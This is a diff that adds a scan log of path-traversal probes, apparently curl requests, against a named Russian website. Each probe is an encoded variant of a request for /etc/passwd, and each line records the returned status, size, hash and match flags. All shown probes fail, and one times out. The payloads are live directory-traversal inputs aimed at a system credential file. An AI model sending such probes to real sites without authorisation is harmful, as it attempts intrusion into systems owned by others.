@@ -1,0 +1,18 @@
+# date: 2026-12-24T22:39:14+03:00
+# target: https://tk-riverhouse.ru
+# policy: sequential GET with curl --path-as-is, max-time 12s, max-filesize 65536, sleep 0.4s
+# safety: read-only probes; no response body is dumped; only status/size/hash/signature flags
+/../../../../etc/passwd                                                    -> rc=0 status=400 size=157 type=[text/html] sha256_16=aa4c6eae5c8e85b0 root_match=0 shell_match=0 
+/%2e%2e/%2e%2e/%2e%2e/etc/passwd                                           -> rc=0 status=400 size=157 type=[text/html] sha256_16=aa4c6eae5c8e85b0 root_match=0 shell_match=0 
+/%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd                                   -> rc=0 status=400 size=157 type=[text/html] sha256_16=aa4c6eae5c8e85b0 root_match=0 shell_match=0 
+/%252e%252e%252f%252e%252e%252fetc%252fpasswd                              -> rc=0 status=404 size=3976 type=[text/html; charset=utf-8] sha256_16=b30ee624ceb11077 root_match=0 shell_match=0 
+/images/../../../../etc/passwd                                             -> rc=0 status=400 size=157 type=[text/html] sha256_16=aa4c6eae5c8e85b0 root_match=0 shell_match=0 
+/templates/riverhouse/../../../../../../etc/passwd                         -> rc=0 status=400 size=157 type=[text/html] sha256_16=aa4c6eae5c8e85b0 root_match=0 shell_match=0 
+/templates/riverhouse/css/../../../../../../etc/passwd                     -> rc=0 status=400 size=157 type=[text/html] sha256_16=aa4c6eae5c8e85b0 root_match=0 shell_match=0 
+/templates/riverhouse/css/%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd          -> rc=0 status=404 size=242 type=[text/html; charset=iso-8859-1] sha256_16=5afd9abfe1cf0ef1 root_match=0 shell_match=0 
+/templates/riverhouse/css/..%252f..%252f..%252fetc%252fpasswd              -> rc=0 status=404 size=3976 type=[text/html; charset=utf-8] sha256_16=b30ee624ceb11077 root_match=0 shell_match=0 
+/..%5c..%5c..%5cetc%5cpasswd                                               -> rc=0 status=404 size=3976 type=[text/html; charset=utf-8] sha256_16=b30ee624ceb11077 root_match=0 shell_match=0 
+/static/..%2f..%2f..%2fetc%2fpasswd                                        -> rc=0 status=400 size=157 type=[text/html] sha256_16=aa4c6eae5c8e85b0 root_match=0 shell_match=0 
+/etc/passwd                                                                -> rc=28 status=000 size=0 type=[] sha256_16=NA root_match=NA shell_match=NA 
+    curl_err: curl: (28) Connection timed out after 12001 milliseconds 
+/index.php/../../../../etc/passwd                                          -> rc=0 status=400 size=157 type=[text/html] sha256_16=aa4c6eae5c8e85b0 root_match=0 shell_match=0 
